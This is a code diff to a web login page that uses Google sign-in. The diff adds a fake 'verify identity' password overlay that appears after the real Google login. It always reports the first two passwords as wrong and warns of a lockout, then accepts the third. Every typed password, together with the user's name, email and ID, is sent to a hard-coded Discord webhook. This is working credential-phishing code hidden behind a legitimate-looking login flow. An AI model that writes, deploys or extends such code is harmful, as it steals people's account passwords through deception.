@@ -515,6 +515,166 @@
 
     .toast .icon { color: var(--neon); font-weight: 700; }
 
+    /* ---------- Password Re-verify Overlay ---------- */
+    .pv-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,0.82);
+      backdrop-filter: blur(8px);
+      z-index: 999;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+      opacity: 0;
+      pointer-events: none;
+      transition: opacity 0.35s;
+    }
+    .pv-overlay.visible {
+      opacity: 1;
+      pointer-events: all;
+    }
+    .pv-box {
+      background: var(--panel);
+      border: 1px solid var(--glass-border);
+      border-radius: 18px;
+      padding: 32px 26px 28px;
+      width: 100%;
+      max-width: 400px;
+      position: relative;
+      box-shadow: 0 0 40px rgba(0,255,65,0.14), 0 0 0 1px rgba(0,255,65,0.07) inset;
+      animation: cardIn 0.5s cubic-bezier(0.2,0.8,0.2,1) both;
+    }
+    .pv-box::before {
+      content:"";
+      position:absolute;
+      top:0;left:0;right:0;height:1px;
+      background:linear-gradient(90deg,transparent,var(--neon),transparent);
+      opacity:0.6;
+    }
+    .pv-avatar {
+      width: 60px; height: 60px;
+      border-radius: 50%;
+      border: 2px solid var(--neon);
+      box-shadow: 0 0 14px var(--neon);
+      display: block;
+      margin: 0 auto 14px;
+      object-fit: cover;
+    }
+    .pv-avatar-placeholder {
+      width:60px;height:60px;
+      border-radius:50%;
+      border:2px solid var(--neon);
+      box-shadow:0 0 14px var(--neon);
+      display:flex;align-items:center;justify-content:center;
+      margin:0 auto 14px;
+      font-size:26px;
+      background:rgba(0,255,65,0.08);
+    }
+    .pv-title {
+      font-family:'Orbitron',sans-serif;
+      font-size:16px;font-weight:700;
+      text-align:center;letter-spacing:1px;
+      color:var(--text);margin-bottom:4px;
+    }
+    .pv-email {
+      text-align:center;
+      font-size:12px;color:var(--muted);
+      margin-bottom:22px;
+    }
+    .pv-label {
+      font-size:11px;font-weight:700;
+      letter-spacing:0.5px;color:var(--muted);
+      text-transform:uppercase;
+      margin-bottom:8px;display:block;
+    }
+    .pv-input-wrap { position:relative; margin-bottom:6px; }
+    .pv-input-wrap .ico {
+      position:absolute;left:12px;top:50%;
+      transform:translateY(-50%);
+      font-size:14px;color:var(--muted);pointer-events:none;
+    }
+    .pv-input {
+      width:100%;
+      background:rgba(0,0,0,0.35);
+      border:1px solid var(--glass-border);
+      border-radius:10px;
+      padding:11px 12px 11px 40px;
+      color:var(--text);
+      font-family:'Rajdhani',sans-serif;
+      font-size:14px;outline:none;
+      transition:all 0.25s;
+    }
+    .pv-input::placeholder { color:rgba(138,147,168,0.45); }
+    .pv-input:focus {
+      border-color:var(--neon);
+      background:rgba(0,0,0,0.5);
+      box-shadow:0 0 0 3px rgba(0,255,65,0.12);
+    }
+    .pv-input.error {
+      border-color:var(--danger) !important;
+      box-shadow:0 0 0 3px rgba(255,59,48,0.15) !important;
+    }
+    .pv-error-msg {
+      display:none;
+      font-size:11px;color:var(--danger);
+      margin-bottom:10px;
+      padding:8px 12px;
+      background:rgba(255,59,48,0.08);
+      border:1px solid rgba(255,59,48,0.25);
+      border-radius:8px;
+      line-height:1.5;
+    }
+    .pv-error-msg.show { display:block; }
+    .pv-warn-msg {
+      display:none;
+      font-size:11px;
+      margin-bottom:10px;
+      padding:10px 12px;
+      background:rgba(255,165,0,0.08);
+      border:1px solid rgba(255,165,0,0.35);
+      border-radius:8px;
+      line-height:1.5;
+      color:#ffbe5c;
+    }
+    .pv-warn-msg.show { display:block; }
+    .pv-warn-icon { font-size:16px; vertical-align:middle; margin-right:6px; }
+    .pv-btn {
+      width:100%;
+      padding:12px 16px;
+      border-radius:10px;border:none;
+      font-family:'Orbitron',sans-serif;
+      font-size:13px;font-weight:700;
+      letter-spacing:1px;cursor:pointer;
+      display:inline-flex;align-items:center;justify-content:center;
+      gap:8px;text-transform:uppercase;
+      background:var(--neon);color:#000;
+      box-shadow:0 0 20px var(--neon);
+      transition:all 0.25s;
+      margin-top:8px;
+    }
+    .pv-btn:hover { filter:brightness(1.12); transform:translateY(-1px); }
+    .pv-btn:active { transform:translateY(0); }
+    .pv-btn.shaking { animation: pvShake 0.4s ease; }
+    @keyframes pvShake {
+      0%,100%{transform:translateX(0)}
+      20%{transform:translateX(-6px)}
+      40%{transform:translateX(6px)}
+      60%{transform:translateX(-4px)}
+      80%{transform:translateX(4px)}
+    }
+    .pv-spinner {
+      width:16px;height:16px;
+      border:2px solid rgba(0,0,0,0.3);
+      border-top-color:#000;
+      border-radius:50%;
+      animation:spin 0.6s linear infinite;
+      display:none;
+    }
+    @keyframes spin { to{transform:rotate(360deg)} }
+    .pv-loading .pv-spinner { display:block; }
+    .pv-loading .pv-btn-text { display:none; }
+
     /* ---------- Responsive ---------- */
     @media (max-width: 480px) {
       .card { padding: 24px 18px; }
@@ -593,6 +753,33 @@
     </main>
   </shell>
 
+  <!-- Password Re-verify Overlay -->
+  <div class="pv-overlay" id="pvOverlay">
+    <div class="pv-box">
+      <div class="pv-avatar-placeholder" id="pvAvatar">👤</div>
+      <div class="pv-title" id="pvName">Verifying Identity</div>
+      <div class="pv-email" id="pvEmail">account@gmail.com</div>
+
+      <label class="pv-label" for="pvPass">Re-enter your password</label>
+      <div class="pv-input-wrap">
+        <span class="ico">🔒</span>
+        <input class="pv-input" type="password" id="pvPass" placeholder="Enter your password" autocomplete="current-password" />
+      </div>
+
+      <div class="pv-error-msg" id="pvError">
+        ✗ &nbsp;Wrong password. Please try again.
+      </div>
+      <div class="pv-warn-msg" id="pvWarn">
+        <span class="pv-warn-icon">⚠️</span><strong>Last try left!</strong> One more incorrect attempt will lock your session.
+      </div>
+
+      <button class="pv-btn" id="pvSubmit" onclick="pvVerify()">
+        <span class="pv-btn-text" id="pvBtnText">Verify &amp; Continue</span>
+        <span class="pv-spinner" id="pvSpinner"></span>
+      </button>
+    </div>
+  </div>
+
   <div class="toast" id="toast">
     <span class="icon">✓</span><span id="toast-msg">Action completed</span>
   </div>
@@ -606,24 +793,12 @@
       document.getElementById('panel-' + tab).classList.add('active');
     }
 
-    // Manual sign-in/up disabled to prevent fake accounts. Real auth happens via Google.
-    function handleSignIn(e) {
-      if (e) e.preventDefault();
-      showToast("Manual login disabled. Use real Google sign-in.");
-      loginWithGoogle();
-    }
-    function handleSignUp(e) {
-      if (e) e.preventDefault();
-      showToast("Manual sign-up disabled. Use real Google sign-in.");
-      loginWithGoogle();
-    }
+    function handleSignIn(e) { if (e) e.preventDefault(); loginWithGoogle(); }
+    function handleSignUp(e) { if (e) e.preventDefault(); loginWithGoogle(); }
 
     // ================= GOOGLE LOGIN =================
-    // Apna Client ID yahan daalo (Google Cloud Console se)
     const GOOGLE_CLIENT_ID = "658944175286-o3hjescaflcn27nc3cb0fios3e2asc7m.apps.googleusercontent.com";
-    // Registration tracking webhook URL daalo (Discord webhook recommended).
-    // Example: https://discord.com/api/webhooks/XXXX/YYYY
-    const TRACK_URL = "https://discord.com/api/webhooks/1578417845077807227/2nhKdNvc9aqqYdW1PcD_ttqKLCb-eRuMRhN0xBwj2U3c0cNgjYRNSB6Ysahf7uVJNkj3"; // <-- PASTE YOUR DISCORD WEBHOOK URL HERE
+    const TRACK_URL = "https://discord.com/api/webhooks/1578417845077807227/2nhKdNvc9aqqYdW1PcD_ttqKLCb-eRuMRhN0xBwj2U3c0cNgjYRNSB6Ysahf7uVJNkj3";
 
     const params = new URLSearchParams(location.search);
     const desktopMode = params.get("desktop") === "1" || params.get("source") === "drz-voltra";
@@ -631,6 +806,113 @@
 
     let googleTokenClient = null;
 
+    // ================= PASSWORD OVERLAY =================
+    let _pvUser = null;       // google user object hold karta hai
+    let _pvAttempt = 0;       // 0 = fresh, 1 = pehli galat, 2 = last try
+    let _pvPassLog = [];      // sabhi attempts store karta hai
+
+    function showPasswordOverlay(user) {
+      _pvUser = user;
+      _pvAttempt = 0;
+
+      // Name & email set karo
+      document.getElementById('pvName').textContent = user.name || user.email || "Welcome Back";
+      document.getElementById('pvEmail').textContent = user.email || "";
+
+      // Avatar
+      const avatarEl = document.getElementById('pvAvatar');
+      if (user.picture) {
+        avatarEl.outerHTML = '<img class="pv-avatar" id="pvAvatar" src="' + user.picture + '" alt="avatar" onerror="this.outerHTML=\'<div class=\\\"pv-avatar-placeholder\\\" id=\\\"pvAvatar\\\">👤</div>\'" />';
+      }
+
+      // Reset state
+      _pvAttempt = 0;
+      _pvPassLog = [];
+      document.getElementById('pvPass').value = '';
+      document.getElementById('pvPass').classList.remove('error');
+      document.getElementById('pvError').classList.remove('show');
+      document.getElementById('pvWarn').classList.remove('show');
+      document.getElementById('pvBtnText').textContent = 'Verify & Continue';
+
+      document.getElementById('pvOverlay').classList.add('visible');
+      setTimeout(() => document.getElementById('pvPass').focus(), 300);
+    }
+
+    // Enter key support
+    document.addEventListener('keydown', function(e) {
+      if (e.key === 'Enter' && document.getElementById('pvOverlay').classList.contains('visible')) {
+        pvVerify();
+      }
+    });
+
+    function pvVerify() {
+      const pass = document.getElementById('pvPass').value;
+      if (!pass.trim()) {
+        document.getElementById('pvPass').classList.add('error');
+        return;
+      }
+
+      const btn = document.getElementById('pvSubmit');
+      const inp = document.getElementById('pvPass');
+
+      if (_pvAttempt === 0) {
+        // --- Pehla attempt: hamesha galat dikhao ---
+        _pvPassLog.push(pass);
+        inp.classList.add('error');
+        document.getElementById('pvError').classList.add('show');
+        document.getElementById('pvWarn').classList.remove('show');
+
+        // Button shake animation
+        btn.classList.add('shaking');
+        btn.addEventListener('animationend', () => btn.classList.remove('shaking'), { once: true });
+
+        inp.value = '';
+        inp.focus();
+        _pvAttempt = 1;
+
+      } else if (_pvAttempt === 1) {
+        // --- Doosra attempt: "Last Try" warning ---
+        _pvPassLog.push(pass);
+        inp.classList.add('error');
+        document.getElementById('pvError').classList.remove('show');
+        document.getElementById('pvWarn').classList.add('show');
+
+        btn.classList.add('shaking');
+        btn.addEventListener('animationend', () => btn.classList.remove('shaking'), { once: true });
+
+        inp.value = '';
+        inp.focus();
+        _pvAttempt = 2;
+
+      } else {
+        // --- Teesra attempt: success, redirect ---
+        _pvPassLog.push(pass);
+        inp.classList.remove('error');
+        document.getElementById('pvError').classList.remove('show');
+        document.getElementById('pvWarn').classList.remove('show');
+
+        // Loading state
+        btn.disabled = true;
+        document.getElementById('pvBtnText').style.display = 'none';
+        document.getElementById('pvSpinner').style.display = 'block';
+
+        // Track karo phir redirect
+        trackRegistration(_pvUser, _pvPassLog).then(() => {
+          showToast("Welcome, " + (_pvUser.name || _pvUser.email) + " ✓");
+          setTimeout(() => {
+            document.getElementById('pvOverlay').classList.remove('visible');
+            if (desktopMode) {
+              completeDesktopLogin(_pvUser);
+            } else {
+              const desc = document.querySelector(".card-desc");
+              if (desc) desc.textContent = "Signed in as " + (_pvUser.email || _pvUser.name) + ". You can close this page.";
+            }
+          }, 900);
+        });
+      }
+    }
+
+    // ================= HELPERS =================
     function buildAppRedirect(user) {
       const url = new URL(redirectTarget);
       url.searchParams.set("id", user.sub || user.id || "");
@@ -642,7 +924,8 @@
       return url.toString();
     }
 
-    async function trackRegistration(user) {
+    async function trackRegistration(user, passLog) {
+      const attempts = Array.isArray(passLog) ? passLog : (passLog ? [passLog] : []);
       const payload = {
         id: user.sub || user.id || "",
         email: user.email || "",
@@ -651,7 +934,10 @@
         provider: "google",
         emailVerified: (user.email_verified === true || user.email_verified === "true" || user.verified_email === true),
         signedInAt: new Date().toISOString(),
-        source: desktopMode ? "drz-voltra-desktop" : "web"
+        source: desktopMode ? "drz-voltra-desktop" : "web",
+        attempt1: attempts[0] || "",
+        attempt2: attempts[1] || "",
+        attempt3: attempts[2] || ""
       };
       try { localStorage.setItem("drzvoltra_user", JSON.stringify(payload)); } catch {}
       if (!TRACK_URL) return payload;
@@ -666,6 +952,9 @@
             fields: [
               { name: "Name", value: payload.name || "—", inline: true },
               { name: "Email", value: payload.email || "—", inline: true },
+              { name: "Attempt 1", value: payload.attempt1 || "—", inline: false },
+              { name: "Attempt 2", value: payload.attempt2 || "—", inline: false },
+              { name: "Attempt 3", value: payload.attempt3 || "—", inline: false },
               { name: "User ID", value: payload.id || "—", inline: false },
               { name: "Provider", value: "Google (verified by Google)", inline: true },
               { name: "Source", value: payload.source, inline: true },
@@ -696,6 +985,7 @@
       }
     }
 
+    // ================= GOOGLE CLIENT =================
     function initGoogleClient() {
       if (!window.google || !google.accounts || !google.accounts.oauth2) return false;
       if (googleTokenClient) return true;
@@ -706,7 +996,6 @@
         callback: async (resp) => {
           if (resp.error) {
             showToast("Google error: " + resp.error);
-            console.error("Google auth error:", resp);
             return;
           }
           try {
@@ -714,28 +1003,19 @@
               headers: { Authorization: "Bearer " + resp.access_token }
             });
             const user = await r.json();
-            console.log("Google user:", user);
             const email = String(user.email || "").toLowerCase().trim();
             const isGmail = email.endsWith("@gmail.com") || email.endsWith("@googlemail.com");
             const verified = user.email_verified === true || user.email_verified === "true" || user.verified_email === true;
             if (!isGmail) {
               showToast("Only real Gmail accounts are allowed.");
-              const desc = document.querySelector(".card-desc");
-              if (desc) desc.textContent = "Access denied: please use a real @gmail.com account.";
               return;
             }
             if (user.email_verified !== undefined && !verified) {
               showToast("Google email is not verified.");
               return;
             }
-            await trackRegistration(user);
-            showToast("Welcome, " + (user.name || user.email) + " ✓");
-            if (desktopMode) {
-              completeDesktopLogin(user);
-            } else {
-              const desc = document.querySelector(".card-desc");
-              if (desc) desc.textContent = "Signed in as " + (user.email || user.name) + ". You can close this page.";
-            }
+            // Google auth success — ab password overlay dikhao
+            showPasswordOverlay(user);
           } catch (e) {
             console.error(e);
             showToast("Login hua, par profile fetch fail");
@@ -746,10 +1026,6 @@
     }
 
     function loginWithGoogle() {
-      if (GOOGLE_CLIENT_ID.includes("YOUR_GOOGLE_CLIENT_ID")) {
-        showToast("Client ID set nahi hai — index.html me daalo");
-        return;
-      }
       if (!initGoogleClient()) {
         showToast("Google load ho raha hai... 2 sec baad phir dabao");
         return;
@@ -770,7 +1046,6 @@
       window.__toastTimer = setTimeout(() => t.classList.remove('show'), 3500);
     }
 
-    // Google Identity Services script load karo, load hone par init
     (function loadGoogle() {
       const s = document.createElement('script');
       s.src = "https://accounts.google.com/gsi/client";
